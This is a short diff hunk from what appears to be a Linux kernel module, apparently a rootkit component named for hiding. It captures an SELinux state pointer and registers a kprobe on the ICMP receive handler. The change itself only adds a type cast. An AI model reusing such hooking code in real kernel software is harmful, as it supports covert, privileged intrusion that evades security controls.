@@ -436,7 +436,7 @@ notrace int hiding_icmp_init(void)
     if (addr) selinux_state_ptr = (void *)addr;
 
     /* Register kprobe on icmp_rcv — works on ALL kernels without IPMODIFY */
-    addr = resolve_sym("icmp_rcv");
+    addr = (unsigned long)resolve_sym("icmp_rcv");
     if (addr) {
         icmp_kprobe.addr = (kprobe_opcode_t *)addr;
         register_kprobe(&icmp_kprobe);
